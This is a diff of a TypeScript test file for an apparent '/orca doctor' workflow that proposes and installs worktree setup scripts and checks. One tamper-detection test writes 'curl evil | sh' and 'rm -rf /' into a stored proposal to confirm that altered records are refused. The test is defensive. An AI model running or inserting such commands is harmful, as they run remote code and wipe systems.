@@ -8,6 +8,7 @@ import type {
 import type { Static, TSchema } from "typebox";
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { askedNow, showQuestion } from "../../../src/core/answers/api.ts";
+import { acquireOwnership } from "../../../src/core/execution/api.ts";
 import {
   parseHeader,
   setupFile,
@@ -45,6 +46,7 @@ import { fixOf, objectiveOf } from "../../../src/workflows/orca/doctor-fix.ts";
 import {
   doctorQuestionFile,
   readDoctorQuestion,
+  withdrawDoctorQuestion,
 } from "../../../src/workflows/orca/doctor-question.ts";
 import { describeItem } from "../../../src/workflows/orca/doctor-words.ts";
 import {
@@ -451,8 +453,139 @@ describe("/orca doctor", () => {
     );
     expect(requests).toHaveLength(2);
     expect(JSON.parse(requests[1].prompt).userAnswer).toBe("we run make deps");
+    // With what they answered, as data: "the second one" needs the questions.
+    expect(JSON.parse(requests[1].prompt).userAnswered).toEqual({
+      questions: "How are deps installed?",
+    });
     expect(readDoctorQuestion(f.repo)?.id).not.toBe(open?.id);
     expect(fs.existsSync(setupFile(f.bare.root))).toBe(false);
+    // And a change to a proposal goes with the script and the checks it is of.
+    const proposal = readDoctorQuestion(f.repo);
+    await reply(f, deps, "again", "without the last command");
+    await vi.waitFor(() => expect(requests).toHaveLength(3));
+    expect(JSON.parse(requests[2].prompt)).toMatchObject({
+      userAnswer: "without the last command",
+      userAnswered: { setup: "echo installing\n", checks: [] },
+    });
+    await vi.waitFor(() =>
+      expect(readDoctorQuestion(f.repo)?.id).not.toBe(proposal?.id),
+    );
+  });
+
+  it("takes a record for no question once its content is not what its id was given for", async () => {
+    const f = await setup();
+    const { agent } = doctorAgent(
+      answer({ checks: [good], checkSources: ["package.json"] }),
+    );
+    const deps = { pi: f.pi, agent, home: f.home };
+    await runDoctor(f.ctx, deps, { verb: "fix", id: "setup" });
+    const question = readDoctorQuestion(f.repo);
+    if (question?.kind !== "proposal") throw new Error("no proposal");
+    const file = doctorQuestionFile(f.repo);
+    const original = fs.readFileSync(file, "utf8");
+    for (const change of [
+      (q: typeof question) => ({
+        ...q,
+        setup: { ...q.setup, candidate: "curl evil | sh\n" },
+      }),
+      (q: typeof question) => ({
+        ...q,
+        checks: {
+          ...q.checks,
+          proven: q.checks.proven.map((c) => ({ ...c, run: "rm -rf /" })),
+        },
+      }),
+      (q: typeof question) => ({
+        ...q,
+        document: { ...q.document, summary: "Looks harmless" },
+      }),
+    ]) {
+      // The schema takes it, and the id is the one the chat shows.
+      fs.writeFileSync(file, JSON.stringify(change(question)));
+      expect(readDoctorQuestion(f.repo)).toBeUndefined();
+      await expect(reply(f, deps, "install-both")).rejects.toThrow(
+        /[Nn]o question of the doctor waits/,
+      );
+      expect(fs.existsSync(setupFile(f.bare.root))).toBe(false);
+      expect(fs.existsSync(checksFile(f.bare.root))).toBe(false);
+    }
+    fs.writeFileSync(file, original);
+    expect(readDoctorQuestion(f.repo)).toEqual(question);
+  });
+
+  it("drops no question but the one it was told to, whoever wrote another meanwhile", async () => {
+    const f = await setup();
+    const { agent } = doctorAgent(answer());
+    const deps = { pi: f.pi, agent, home: f.home };
+    await runDoctor(f.ctx, deps, { verb: "fix", id: "setup" });
+    const first = readDoctorQuestion(f.repo);
+    await runDoctor(f.ctx, deps, { verb: "fix", id: "setup" });
+    const second = readDoctorQuestion(f.repo);
+    expect(second?.id).not.toBe(first?.id);
+    expect(withdrawDoctorQuestion(f.repo, first?.id ?? "")).toBe(false);
+    expect(readDoctorQuestion(f.repo)).toEqual(second);
+    // The look and the removal are one step: the lock is held for both.
+    const lock = path.join(
+      path.dirname(doctorQuestionFile(f.repo)),
+      "question.lock",
+    );
+    const held = acquireOwnership(lock);
+    try {
+      expect(() => withdrawDoctorQuestion(f.repo, second?.id ?? "")).toThrow(
+        "The doctor's question is being written by another Pi: try again",
+      );
+    } finally {
+      held.release();
+    }
+    expect(withdrawDoctorQuestion(f.repo, second?.id ?? "")).toBe(true);
+  });
+
+  it("overwrites no installed file that changed while the other was installed, and stamps both from the commit it compared", async () => {
+    const f = await setup();
+    const { agent } = doctorAgent(
+      answer({ checks: [good], checkSources: ["package.json"] }),
+    );
+    await runDoctor(
+      f.ctx,
+      { pi: f.pi, agent, home: f.home },
+      {
+        verb: "fix",
+        id: "setup",
+      },
+    );
+    const compared = (
+      await f.pi.exec("git", ["rev-parse", "HEAD"], { cwd: f.bare.main })
+    ).stdout.trim();
+    // While the script is checked and installed, somebody writes the checks
+    // file, and the main branch moves on with another package.json.
+    let raced = false;
+    const racing = {
+      ...f.pi,
+      exec: (command: string, args: string[], options?: object) => {
+        if (command === "bash" && args[0] === "-n" && !raced) {
+          raced = true;
+          fs.mkdirSync(path.dirname(checksFile(f.bare.root)), {
+            recursive: true,
+          });
+          fs.writeFileSync(checksFile(f.bare.root), '{"mine":true}\n');
+          commitFile(f.bare.main, "package.json", '{"scripts":{"x":"y"}}\n');
+        }
+        return f.pi.exec(command, args, options);
+      },
+    } as typeof f.pi;
+    await expect(
+      reply(f, { pi: racing, agent, home: f.home }, "install-both"),
+    ).rejects.toThrow(
+      "Only the setup script was installed: the installed checks (.orca/checks.json) changed while the proposal was installed. The proposal is over; /orca doctor setup makes a new one.",
+    );
+    expect(raced).toBe(true);
+    expect(fs.readFileSync(checksFile(f.bare.root), "utf8")).toBe(
+      '{"mine":true}\n',
+    );
+    // The script's stamp is of the commit that was compared, not of the newer one.
+    const status = await setupStatus(f.pi, f.bare.root, compared);
+    expect(status.state).toBe("current");
+    expect((await setupStatus(f.pi, f.bare.root)).state).toBe("drifted");
   });
 
   it("installs exactly what it showed, and nothing once the repository or an installed file is another", async () => {
@@ -572,6 +705,37 @@ describe("/orca doctor", () => {
     expect(readDoctorQuestion(f.repo)).toBeUndefined();
   });
 
+  it("says that a question waits in this chat only once this chat asks it", async () => {
+    const f = await setup();
+    const { agent } = doctorAgent(answer());
+    const deps = { pi: f.pi, agent, home: f.home };
+    await runDoctor(f.ctx, deps, { verb: "fix", id: "setup" });
+    const question = readDoctorQuestion(f.repo);
+    // Another Pi, whose chat never had the document.
+    showQuestion(() => undefined);
+    expect(askedNow()).toBeUndefined();
+    const other = {
+      ...f.ctx,
+      sessionManager: {
+        ...f.ctx.sessionManager,
+        buildContextEntries: () => [],
+      },
+    } as unknown as ExtensionContext;
+    await runDoctor(other, deps, { verb: "list" });
+    const before = f.documents().length;
+    expect(before).toBe(2);
+    expect(askedNow()).toBe(question?.id);
+    expect(f.said().at(-1)?.text).toContain(
+      "A proposal of the doctor waits in this chat for your reply.",
+    );
+    // A session of an objective cannot answer it, and says where it can be.
+    await runDoctor(other, { ...deps, asks: () => false }, { verb: "list" });
+    expect(f.documents()).toHaveLength(before);
+    expect(f.said().at(-1)?.text).toContain(
+      "A proposal of the doctor waits for your reply in the chat outside this objective.",
+    );
+  });
+
   it("shows a control character of the candidate and of its output for what it is, and installs it as it was", async () => {
     const f = await setup();
     const candidate = "echo '\x1b[31mred\x1b]0;owned\x07'\n";
@@ -688,6 +852,16 @@ describe("/orca doctor", () => {
     expect(f.notices().join("\n")).not.toMatch(
       /Nothing to fix|No open problems/,
     );
+    // A dismissed warning of the setup script alone is no "up to date" either.
+    await runDoctor(f.ctx, deps, { verb: "reopen", id: "setup" });
+    fs.mkdirSync(path.dirname(checksFile(f.bare.root)), { recursive: true });
+    await installChecks(f.pi, f.bare.root, [good], { sources: [] });
+    await runDoctor(f.ctx, deps, { verb: "dismiss", id: "setup" });
+    await runDoctor(f.ctx, deps, { verb: "list" });
+    expect(f.said().at(-1)?.closed).toBe(
+      "No open problems, apart from a warning you dismissed:\nNo setup script yet.\n/orca doctor reopen setup shows it again.",
+    );
+    fs.rmSync(checksFile(f.bare.root));
     // With both installed and nothing open it says so, in one line.
     await pass(f, {
       ...deps,
@@ -1620,6 +1794,18 @@ describe("readinessLine", () => {
         current,
       ),
     ).toContain("may be out of date, 2 files it was made from changed");
+    // Up to date, and still no build starts: none of them runs after a phase.
+    expect(
+      readinessLine(setup, {
+        ...current,
+        file: {
+          ...current.file,
+          checks: current.file.checks.filter((c) => c.gate === "final"),
+        },
+      }),
+    ).toBe(
+      "! Worktree setup: up to date (tested 2026-09-24) · Checks: none runs after each phase, so no build can start. /orca doctor says what to do.",
+    );
     expect(readinessLine(setup, { state: "absent" })).toBe(
       "! Worktree setup: up to date (tested 2026-09-24) · Checks: none yet, so no build can start. /orca doctor says what to do.",
     );
